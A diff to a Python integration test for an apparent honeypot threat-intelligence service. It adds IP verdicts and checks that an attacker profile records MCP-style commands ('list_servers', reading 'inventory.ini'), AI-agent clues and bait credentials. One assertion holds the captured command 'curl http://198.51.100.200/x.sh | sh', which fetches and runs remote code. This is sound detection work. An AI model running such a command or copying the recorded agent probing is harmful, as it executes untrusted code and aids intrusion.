@@ -41,6 +41,8 @@ def test_from_log_files_to_verdicts(client, db, now):
         "203.0.113.81": {"MLS016"},
         "203.0.113.90": {"MLS024"},
         "203.0.113.91": {"MLS024", "MLS025"},
+        "203.0.113.95": {"MLS026", "MLS027"},
+        "198.51.100.95": {"MLS026"},
     }
 
     threatIntel.recompute_threats(db)
@@ -57,13 +59,23 @@ def test_from_log_files_to_verdicts(client, db, now):
         "203.0.113.81": "suspicious",
         "203.0.113.90": "suspicious",
         "203.0.113.91": "malicious",
+        "203.0.113.95": "malicious",
+        "198.51.100.95": "benign",
         "198.51.100.90": "benign",
         "198.51.100.30": "benign",
         "198.51.100.80": "benign",
+        "198.51.100.96": "benign",
     }
 
     profile = client.get("/api/attackers/203.0.113.10").get_json()
     assert [c["command"] for s in profile["sessions"] for c in s["commands"]] == [
         "id", "curl http://198.51.100.200/x.sh | sh"]
+
+    profile = client.get("/api/attackers/203.0.113.95").get_json()
+    assert [c["command"] for s in profile["sessions"] for c in s["commands"]] == [
+        "list_servers", 'read_file {"path": "inventory.ini"}']
+    assert [c["label"] for c in profile["agent_clues"]] == ["AI tool declared", "MCP tools used"]
+    assert profile["bait"][0]["user"] == "svc-report" and profile["bait"][0]["used_at"] is None
+    assert client.get("/api/attackers/203.0.113.10").get_json()["agent_clues"] == []
 
     assert rule_engine.run_due_rules(now=now, mongo_uri=os.environ["MONGO_URI"], db_name=db.name)["alerts"] == 0
